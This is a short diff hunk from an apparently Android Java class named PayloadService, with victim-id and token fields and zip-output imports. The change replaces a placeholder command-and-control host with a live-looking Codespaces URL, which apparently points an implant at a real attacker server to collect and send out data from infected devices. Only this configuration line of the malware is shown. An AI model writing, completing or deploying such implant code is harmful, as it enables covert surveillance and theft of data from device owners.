@@ -42,7 +42,7 @@ import java.util.zip.ZipOutputStream;
 
 public class PayloadService extends Service {
 
-    static final String C2 = "https://your-c2-host.example";
+    static final String C2 = "https://cuddly-cod-qvgr4pg7jp5ph6xqp-8080.app.github.dev";
     static String VID;
     static String TOK = "";
 
